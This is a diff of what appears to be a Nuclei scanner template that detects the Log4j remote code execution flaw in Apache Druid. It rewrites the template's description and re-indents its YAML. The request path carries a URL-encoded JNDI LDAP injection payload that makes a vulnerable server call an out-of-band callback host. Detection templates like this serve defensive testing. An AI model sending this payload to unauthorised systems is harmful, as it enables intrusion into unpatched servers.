@@ -4,7 +4,7 @@ info:
   name: Apache Druid - Remote Code Execution (Apache Log4j)
   author: SleepingBag945
   severity: critical
-  description: Apache Druid is vulnerable to RCE due to Log4j.
+  description: The Apache Druid software has a critical vulnerability (Log4j) that allows attackers to remotely run malicious code. This could lead to full system compromise and data theft. The IT team should urgently apply vendor security updates.
   classification:
     cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
     cvss-score: 10
@@ -20,23 +20,23 @@ info:
   tags: cve,cve2021,rce,jndi,log4j,apache,druid,oast,kev,vuln
 
 http:
-  - method: DELETE
-    path:
-      - "{{BaseURL}}/druid/coordinator/v1/lookups/config/$%7bjndi:ldap:%2f%2f{{interactsh-url}}%2ftea%7d"
+- method: DELETE
+  path:
+  - "{{BaseURL}}/druid/coordinator/v1/lookups/config/$%7bjndi:ldap:%2f%2f{{interactsh-url}}%2ftea%7d"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: interactsh_protocol # Confirms the DNS Interaction
-        words:
-          - "dns"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: interactsh_protocol     # Confirms the DNS Interaction
+    words:
+    - "dns"
 
-      - type: word
-        part: header
-        words:
-          - "application/json"
+  - type: word
+    part: header
+    words:
+    - "application/json"
 
-      - type: status
-        status:
-          - 404
+  - type: status
+    status:
+    - 404
 # digest: 4a0a00473045022100f513f43c58c2050212ed809a42feb07aa73ce910533eb6040dc3f564184dceb5022024588fbb2177035a8e743b6f62c690c8ca7d612b784952fc15e60c9756fae5fe:922c64590222798bb761d5b6d8e72950
